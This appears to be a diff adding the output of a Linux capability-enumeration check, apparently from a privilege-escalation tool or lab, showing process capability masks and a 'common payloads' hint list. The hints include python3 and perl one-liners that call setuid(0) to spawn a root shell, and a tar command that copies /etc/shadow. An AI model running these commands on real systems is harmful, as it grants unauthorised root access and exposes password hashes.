@@ -1,0 +1,14 @@
+=== File capabilities (filesystem-wide) ===
+
+=== Current process capabilities ===
+CapInh:	0000000000000000
+CapPrm:	0000000000000000
+CapEff:	0000000000000000
+CapBnd:	00000000a80425fb
+CapAmb:	0000000000000000
+
+Hint — common payloads:
+  python3 with cap_setuid+ep:  python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
+  perl    with cap_setuid+ep:  perl -e 'use POSIX qw(setuid); POSIX::setuid(0); exec "/bin/bash";'
+  tar     with cap_dac_read_search:  tar -cvf /tmp/s.tar /etc/shadow ; tar -xf /tmp/s.tar -C /tmp
+  ping    with cap_net_raw (info only — not privesc directly)
